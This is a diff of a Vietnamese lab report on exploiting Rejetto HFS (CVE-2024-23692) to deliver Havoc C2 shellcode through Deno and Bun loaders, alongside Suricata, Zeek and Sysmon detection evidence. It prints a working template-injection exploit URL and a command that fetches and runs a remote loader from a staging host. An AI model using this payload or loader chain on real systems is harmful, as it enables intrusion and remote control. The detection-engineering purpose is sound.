@@ -59,7 +59,7 @@ Cài HFS 2.3m, chạy cổng 80 dưới user `windows`, bật "Server" và mở 
 
 Trên WSL: Havoc teamserver; listener loại HTTPS với **Hosts = 192.168.100.1**, bind `0.0.0.0`, **PortBind = PortConn = 443**. Sinh **Demon shellcode (x64)** từ listener đó (SHA256 `cc34518e…`; shellcode chứa chuỗi `192.168.100.1`, không còn domain cũ). Staging HTTP 8080 phục vụ: `bun.exe` (162.563.160 B, bản chính thức v1.5.0, Authenticode ký bởi DigiCert/Codeblog CORP), `bun_loader.js`, `run_bun.bat`, `stage.bat`, `demon.x64.bin` (101.375 B).
 
-*Hình 4.7-2: Cấu hình listener Havoc — Hosts = 192.168.100.1, PortBind/PortConn = 443 (evidence/s7-02-havoc-listener.png).*
+*Hình 4.7-1: Cấu hình listener Havoc — Hosts = 192.168.100.1, PortBind/PortConn = 443 (evidence/s7-02-havoc-listener.png).*
 
 #### 4.7.3.3. Khai thác HFS (CVE-2024-23692)
 
@@ -68,8 +68,8 @@ HFS 2.3m ghép tham số `search` vào nội dung trước khi template engine x
     /?n=%0A&cmd=<lệnh URL-enc>&search=%25xxx%25url%25:%password%}{.exec|{.?cmd.}|timeout=15|out=abc.}{.break.}
 
 - `%25` → `%` kích hoạt symbol `%url%` echo phần URL vào template;
-- `:%password%}` thoát escape để chèn macro `{.exec|{.?cmd.}|timeout=15|out=abc.}` — lấy chuỗi lệnh từ tham số `cmd` và chạy (nhánh captureExec; `--show` dùng thêm `out=abc` + `{.?n.}RESULT:{.?n.}{.^abc.}` để in output, nhưng không có `{.break.}` nên chạy lặp);
-- `{.break.}` để HFS dừng xử lý template sau lần đầu — **thiếu nó, mỗi request chạy lệnh nhiều lần**: đo được 7 lần tải `stage.bat` trong một request (12:29:57 và 12:34:34); cửa sổ 15 phút lúc 11:28–11:33Z có 14 `cmd.exe` + 7 `deno.exe`. Sau khi thêm `{.break.}`: 1 request = 1 tiến trình.
+- `:%password%}` thoát escape để chèn macro `{.exec|{.?cmd.}|timeout=15|out=abc.}` — lấy chuỗi lệnh từ tham số `cmd` và chạy (nhánh captureExec; cả hai nhánh đều `out=abc`; `--show` dùng thêm khối `{.?n.}RESULT:{.?n.}{.^abc.}===={.?n.}` để in output nhưng thiếu `{.break.}` nên chạy lặp);
+- `{.break.}` để HFS dừng xử lý template sau lần đầu — **thiếu nó, mỗi request chạy lệnh nhiều lần**: đo được 7 lần tải `stage.bat` trong một request (12:29:57 và 12:34:34); cửa sổ 15 phút 11:16–11:31Z có 14 `cmd.exe` + 7 `deno.exe` (đo lúc 11:31Z; evidence §8). Sau khi thêm `{.break.}`: 1 request = 1 tiến trình.
 
 Lệnh chạy dưới user của `hfs.exe` (`windows`) và **không dùng PowerShell** — dùng thẳng `cmd /c`; chỉ thử một lần `powershell -enc` và đã bỏ vì OPSEC kém.
 
@@ -90,7 +90,7 @@ Bun được đặt tại `C:\Program Files\Bun\bun.exe` (lý do ở 4.7.4). Scr
 
 Bun chạy: `"C:\Program Files\Bun\bun.exe" run "C:\Users\windows\bun_loader.js"`. Sysmon ghi 3 lần tiến trình `bun.exe` (12:34:53 từ `C:\Users\windows`, 12:39:39 và 12:51:46 từ `C:\Program Files\Bun\`).
 
-*Hình 4.7-1: Havoc client — 3 session `bun.exe` (evidence/s7-01-havoc-sessions.png).*
+*Hình 4.7-2: Havoc client — 3 session `bun.exe` (evidence/s7-01-havoc-sessions.png).*
 
 Trước Bun, đường Deno đã chạy **7 lần** lúc 11:28:44–11:28:56Z (command line `deno.exe run --allow-net --allow-ffi http://192.168.100.1:8080/loader.js`); rule `Suspicious JavaScript Execution via Deno` bắn **7 alert** (event.type allowed) → chuyển sang Bun.
 
@@ -121,8 +121,8 @@ Tổng trong cửa sổ: **193** alert Suricata, **74** `zeek.http`, **74** `zee
 |---|---|---|---|---|
 | Phát hiện khai thác web | Suricata — ET WEB_SPECIFIC_APPS Rejetto HFS Template Injection (CVE-2024-23692) | network | 22 alert / 35 phút | N1 |
 | Dựng lại phiên web | Zeek — `zeek.http` | network | 22 request exploit `GET /?…&cmd=…&search=…` — 200 OK | N2 |
-| Nhận diện tệp đã tải | Zeek — `zeek.file` (size, md5/sha1) | network | stage.bat 293 B; bun.exe 162.563.160 B (không md5); bun_loader.js 1.458 B; demon.x64.bin 101.375 B | N3 |
-| Phát hiện tải công cụ / shellcode | Suricata — ET INFO Python SimpleHTTP ServerBanner (52), ET HUNTING curl UA to Dotted Quad (49), ET HUNTING Rejetto HTTP File Server Response (22), nhóm PE/.bin download (3 rule ×9 + Generic .bin 3), rule khác (6) | network | các rule bắn đúng lúc tải; tổng 193 | N4 |
+| Nhận diện tệp đã tải | Zeek — `zeek.file` (size, md5/sha1) | network | stage.bat 293 B; bun.exe 162.563.160 B (không md5); bun_loader.js 1.458 B; run_bun.bat 136 B (bản cũ 132 B); demon.x64.bin 101.375 B | N3 |
+| Phát hiện tải công cụ / shellcode | Suricata — ET INFO Python SimpleHTTP ServerBanner (52), ET HUNTING curl UA to Dotted Quad (49), ET HUNTING Rejetto HTTP File Server Response (22), 4 rule PE/.bin ×9 (36), ET HUNTING Generic .bin download (3), rule khác (6) | network | các rule bắn đúng lúc tải; tổng 193 | N4 |
 | Phát hiện kênh C2 TLS | Suricata — ET ATTACK_RESPONSE Havoc/Sliver Framework TLS Certificate Observed | network | **3** alert (12:34:59, 12:39:43, 12:51:48) | N5 |
 | Kết nối C2 | Zeek — `zeek.conn` + `zeek.ssl` | network | 54 kết nối .130→.100.1 (52×8080, 2×443 đã đóng), 3 SSL | N6 |
 | Tiến trình + command line trên host | Sysmon (event.code 1) | host | 138 process create (86 cmd, 49 curl, 3 bun) | H1 |
